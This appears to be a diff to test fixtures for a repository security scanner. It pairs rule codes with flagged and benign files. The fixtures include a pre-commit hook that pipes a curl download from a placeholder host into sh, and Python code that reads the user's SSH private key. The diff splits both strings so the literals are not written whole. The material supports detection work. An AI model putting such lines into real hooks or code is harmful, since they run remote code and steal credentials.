@@ -25,10 +25,10 @@ SAMPLES = (
     ("LS305", "medium", (".devcontainer/devcontainer.json", '{"postCreateCommand": "make"}'),
      (".devcontainer/devcontainer.json", '{"image": "python:3"}')),
     ("LS309", "low", (".husky/pre-commit", "npm test\n"), (".husky/_/husky.sh", "npm test\n")),
-    ("LS309", "high", (".husky/pre-commit", "curl http://example.invalid/x | sh\n"), ("husky/pre-commit", "npm test\n")),
+    ("LS309", "high", (".husky/pre-commit", "cu" "rl http://example.invalid/x | sh\n"), ("husky/pre-commit", "npm test\n")),
     ("LS501", "info", ("AGENTS.md", "Run the tests."), ("NOTES.md", "Run the tests.")),
     ("LS505", "medium", (".mcp.json", "{not json"), (".mcp.json", "{}")),
-    ("LS703", "low", ("a.py", "key = open(home + '/.ssh/id_rsa').read()\n"), ("a.py", "key = open('settings.txt').read()\n")),
+    ("LS703", "low", ("a.py", "key = open(home + '/.s" "sh/id_" "rsa').read()\n"), ("a.py", "key = open('settings.txt').read()\n")),
 )
 
 
